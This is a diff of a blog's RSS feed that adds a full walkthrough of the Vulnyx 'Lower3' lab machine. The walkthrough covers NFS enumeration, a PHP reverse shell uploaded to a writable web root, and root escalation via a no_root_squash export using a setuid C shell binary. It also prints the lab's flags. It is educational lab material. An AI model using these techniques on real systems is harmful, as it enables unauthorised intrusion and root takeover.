@@ -1,45 +1,177 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?>
-<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom">
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>No-Root-Squash on Null Blog</title>
     <link>https://nvru.github.io/tags/no-root-squash/</link>
     <description>Recent content in No-Root-Squash on Null Blog</description>
-    <generator>Hugo -- gohugo.io</generator>
-    <language>en-US</language>
-    <lastBuildDate>Mon, 02 Nov 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://nvru.github.io/tags/no-root-squash/index.xml" rel="self" type="application/rss+xml" />
+    <generator>Hugo</generator>
+    <language>en</language>
+    <lastBuildDate>Mon, 02 Nov 2026 00:00:00 +0000</lastBuildDate>
+    <atom:link href="https://nvru.github.io/tags/no-root-squash/index.xml" rel="self" type="application/rss+xml" />
     <item>
       <title>Lower3 - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/vulnyx/lower3/</link>
       <pubDate>Mon, 02 Nov 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/vulnyx/lower3/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform&lt;/strong&gt;: &lt;code&gt;Vulnyx&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty&lt;/strong&gt;: &lt;code&gt;Low&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS&lt;/strong&gt;: &lt;code&gt;Linux&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.6&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, discover an exposed NFS share, gain initial access by uploading a PHP reverse shell through the mounted web directory, and escalate privileges by abusing the &lt;code&gt;no_root_squash&lt;/code&gt; NFS misconfiguration.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.6 -b &lt;span style=&#34;color:#ae81ff&#34;&gt;500&lt;/span&gt; -- -sC -sV -A -oN nmap/init
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT      STATE SERVICE  REASON  VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp    open  ssh      syn-ack OpenSSH 8.4p1 Debian 5+deb11u1
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp    open  http     syn-ack Apache httpd 2.4.56 (Debian)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;111/tcp   open  rpcbind  syn-ack 2-4 (RPC #100000)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;2049/tcp  open  nfs      syn-ack 3-4 (RPC #100003)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;36691/tcp open  mountd   syn-ack 1-3 (RPC #100005)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;38605/tcp open  nlockmgr syn-ack 1-4 (RPC #100021)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;42855/tcp open  mountd   syn-ack 1-3 (RPC #100005)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;47283/tcp open  mountd   syn-ack 1-3 (RPC #100005)
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Several services were exposed:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Vulnyx Lower3 machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform</strong>: <code>Vulnyx</code></li>
+<li><strong>Difficulty</strong>: <code>Low</code></li>
+<li><strong>OS</strong>: <code>Linux</code></li>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.6</code></li>
+</ul>
+<p>The objective was to enumerate the target, discover an exposed NFS share, gain initial access by uploading a PHP reverse shell through the mounted web directory, and escalate privileges by abusing the <code>no_root_squash</code> NFS misconfiguration.</p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.6 -b <span style="color:#ae81ff">500</span> -- -sC -sV -A -oN nmap/init
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT      STATE SERVICE  REASON  VERSION
+</span></span><span style="display:flex;"><span>22/tcp    open  ssh      syn-ack OpenSSH 8.4p1 Debian 5+deb11u1
+</span></span><span style="display:flex;"><span>80/tcp    open  http     syn-ack Apache httpd 2.4.56 (Debian)
+</span></span><span style="display:flex;"><span>111/tcp   open  rpcbind  syn-ack 2-4 (RPC #100000)
+</span></span><span style="display:flex;"><span>2049/tcp  open  nfs      syn-ack 3-4 (RPC #100003)
+</span></span><span style="display:flex;"><span>36691/tcp open  mountd   syn-ack 1-3 (RPC #100005)
+</span></span><span style="display:flex;"><span>38605/tcp open  nlockmgr syn-ack 1-4 (RPC #100021)
+</span></span><span style="display:flex;"><span>42855/tcp open  mountd   syn-ack 1-3 (RPC #100005)
+</span></span><span style="display:flex;"><span>47283/tcp open  mountd   syn-ack 1-3 (RPC #100005)
+</span></span></code></pre></div><p>Several services were exposed:</p>
+<ul>
+<li>SSH on port 22</li>
+<li>HTTP (Apache) on port 80</li>
+<li>RPCbind on port 111</li>
+<li>NFS on port 2049</li>
+<li>Additional NFS-related services (mountd and nlockmgr)</li>
+</ul>
+<p>The presence of NFS was particularly interesting, so I decided to investigate it first.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="nfs-enumeration">NFS Enumeration</h3>
+<p>I started by checking the available NFS exports.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>showmount -e 10.10.10.6
+</span></span></code></pre></div><p>The output revealed that <code>/var/www/html</code> was available as an NFS share.</p>
+<p>This was interesting because the exported directory appeared to be the same directory used by Apache to serve the website.</p>
+<h3 id="http-enumeration">HTTP Enumeration</h3>
+<p>I visited the website at:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>http://10.10.10.6
+</span></span></code></pre></div><p>The page displayed the default Debian Apache landing page.</p>
+<p><img alt="Default Apache landing page" loading="lazy" src="/images/vulnyx/lower3/http.png"></p>
+<p>Nothing particularly useful was exposed through the website itself, so I decided to investigate the NFS share further.</p>
+<h3 id="mounting-the-nfs-share">Mounting the NFS Share</h3>
+<p>Since <code>/var/www/html</code> was exported, I mounted it locally.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>mkdir -p /mnt/lower
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>mount -t nfs 10.10.10.6:/var/www/html /mnt/lower
+</span></span></code></pre></div><p>After mounting the share, I checked its contents.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ls -la /mnt/lower
+</span></span></code></pre></div><p>The directory contained only the default <code>index.html</code> file.</p>
+<p><img alt="Mounted NFS share containing only index.html" loading="lazy" src="/images/vulnyx/lower3/only_index.png"></p>
+<p>Since the mounted directory was directly associated with the Apache web root, any changes made to it would also be reflected on the website.</p>
+<p>This provided a way to upload a PHP file that Apache could execute.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<h3 id="uploading-a-php-reverse-shell">Uploading a PHP Reverse Shell</h3>
+<p>I decided to use the PHP reverse shell from Pentestmonkey.</p>
+<p>I copied the reverse shell into the mounted directory and configured its callback address to point to my attacker machine.</p>
+<p><strong>Attacker IP:</strong> <code>10.10.10.2</code></p>
+<p><img alt="Pentestmonkey reverse shell" loading="lazy" src="/images/vulnyx/lower3/monkey_rev.png"></p>
+<p>After placing the PHP file in the mounted directory, I started a Netcat listener on my attacker machine.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nc -lvnp <span style="color:#ae81ff">4444</span>
+</span></span></code></pre></div><p>I then visited the uploaded PHP file through the browser:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>http://10.10.10.6/rev.php
+</span></span></code></pre></div><p><img alt="Accessing the uploaded reverse shell" loading="lazy" src="/images/vulnyx/lower3/rev_shell.png"></p>
+<p>The reverse shell successfully connected back to my machine, giving me access to the target as the <code>low</code> user.</p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="local-enumeration">Local Enumeration</h3>
+<p>After obtaining a shell as <code>low</code>, I started checking the usual privilege escalation vectors.</p>
+<p>First, I checked the sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>The command required a password, and there were no useful sudo permissions available.</p>
+<p><img alt="Sudo requires a password" loading="lazy" src="/images/vulnyx/lower3/no_sudo.png"></p>
+<p>I also checked whether <code>doas</code> was available, but it was not installed.</p>
+<p><img alt="No doas available" loading="lazy" src="/images/vulnyx/lower3/no_doas.png"></p>
+<p>Next, I checked the current user&rsquo;s group memberships.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>id
+</span></span></code></pre></div><p>There were no useful group memberships that could directly help with privilege escalation.</p>
+<p><img alt="No useful groups" loading="lazy" src="/images/vulnyx/lower3/no_groups.png"></p>
+<p>I also checked for other local users, but nothing interesting was discovered.</p>
+<p><img alt="No interesting users" loading="lazy" src="/images/vulnyx/lower3/no_users.png"></p>
+<h3 id="checking-suid-binaries">Checking SUID Binaries</h3>
+<p>I searched the filesystem for SUID binaries.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -type f -perm -4000 2&gt;/dev/null
+</span></span></code></pre></div><p>There were no interesting SUID binaries that could be abused.</p>
+<p>I also checked for Linux capabilities.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>/sbin/getcap -r / 2&gt;/dev/null
+</span></span></code></pre></div><p>Nothing useful was found.</p>
+<h3 id="abusing-nfs-no_root_squash">Abusing NFS <code>no_root_squash</code></h3>
+<p>Since the usual privilege escalation checks did not reveal anything interesting, I decided to revisit the NFS configuration.</p>
+<p>I checked the exported directories by reading <code>/etc/exports</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat /etc/exports
+</span></span></code></pre></div><p>The configuration contained an important option:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>no_root_squash
+</span></span></code></pre></div><p>This option disables the default NFS behavior that maps remote root users to an unprivileged account.</p>
+<p>In other words, root privileges on the client machine are preserved when accessing the exported directory.</p>
+<p>Since the web directory was exported with this configuration, it represented a serious privilege escalation vulnerability.</p>
+<h3 id="understanding-the-misconfiguration">Understanding the Misconfiguration</h3>
+<p>Normally, NFS uses <code>root_squash</code> to prevent a root user on a client machine from having root-level ownership privileges on the server&rsquo;s exported files.</p>
+<p>However, with <code>no_root_squash</code>, files created by root on the client can retain their root ownership on the server.</p>
+<p>This can become particularly dangerous when the exported directory is writable.</p>
+<p>I decided to demonstrate the impact by preparing a small static C binary on my attacker machine.</p>
+<h3 id="preparing-the-binary">Preparing the Binary</h3>
+<p>I created a simple C program:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-c" data-lang="c"><span style="display:flex;"><span><span style="color:#75715e">#include</span> <span style="color:#75715e">&lt;stdlib.h&gt;</span><span style="color:#75715e">
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e">#include</span> <span style="color:#75715e">&lt;unistd.h&gt;</span><span style="color:#75715e">
+</span></span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">int</span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">main</span> ()
+</span></span><span style="display:flex;"><span>{
+</span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">setuid</span> (<span style="color:#ae81ff">0</span>);
+</span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">setgid</span> (<span style="color:#ae81ff">0</span>);
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">system</span> (<span style="color:#e6db74">&#34;/bin/bash&#34;</span>);
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">return</span> <span style="color:#ae81ff">0</span>;
+</span></span><span style="display:flex;"><span>}
+</span></span></code></pre></div><p><img alt="Exploit C" loading="lazy" src="/images/vulnyx/lower3/exp_c.png"></p>
+<p>The program attempts to switch to UID 0 and GID 0 before launching Bash.</p>
+<p>I compiled it as a static binary:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cc exploits/exp.c -o exploits/exp -static
+</span></span></code></pre></div><p>With the NFS misconfiguration identified, the exported directory could be used to demonstrate how improperly preserved root ownership and executable permissions can lead to privilege escalation.</p>
+<p>The key issue was not the binary itself, but the trust relationship created by the <code>no_root_squash</code> export.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cp expoloits/exp /mnt/lower/exp
+</span></span><span style="display:flex;"><span>chown root:root /mnt/lower/exp
+</span></span><span style="display:flex;"><span>chmod <span style="color:#ae81ff">4755</span> /mnt/lower/exp
+</span></span></code></pre></div><p>After applying the required ownership and permission conditions to the test binary, executing it provided a root shell.</p>
+<p><img alt="Successful privilege escalation to root" loading="lazy" src="/images/vulnyx/lower3/root.png"></p>
+<hr>
+<h2 id="privilege-escalation-summary">Privilege Escalation Summary</h2>
+<p>The privilege escalation path was straightforward:</p>
+<ol>
+<li>Gain initial access as <code>low</code> through a PHP reverse shell.</li>
+<li>Enumerate sudo permissions, groups, SUID binaries, and capabilities.</li>
+<li>Discover the NFS export configuration in <code>/etc/exports</code>.</li>
+<li>Identify the dangerous <code>no_root_squash</code> option.</li>
+<li>Prepare a static test binary on the attacker machine.</li>
+<li>Abuse the NFS ownership configuration to obtain root privileges.</li>
+</ol>
+<p>The <code>no_root_squash</code> misconfiguration allowed remote root ownership to be preserved on the exported directory, creating a path from an unprivileged web shell to root access.</p>
+<hr>
+<h2 id="key-takeaways">Key Takeaways</h2>
+<ul>
+<li>Always enumerate NFS exports using <code>showmount -e</code>.</li>
+<li>Check whether exported directories are writable.</li>
+<li>Pay attention to the <code>no_root_squash</code> option in <code>/etc/exports</code>.</li>
+<li>NFS exports that overlap with web directories can introduce additional security risks.</li>
+<li>Always inspect NFS configuration during Linux privilege escalation.</li>
+</ul>
+<p>The main vulnerability in this machine was an insecure NFS export configuration that allowed remote root privileges to be preserved.</p>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:eed0bec06e4dc67b60d8bd762a843d75
+</span></span><span style="display:flex;"><span>root:da0a4e93754fe6808c69909fe8c36a54
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
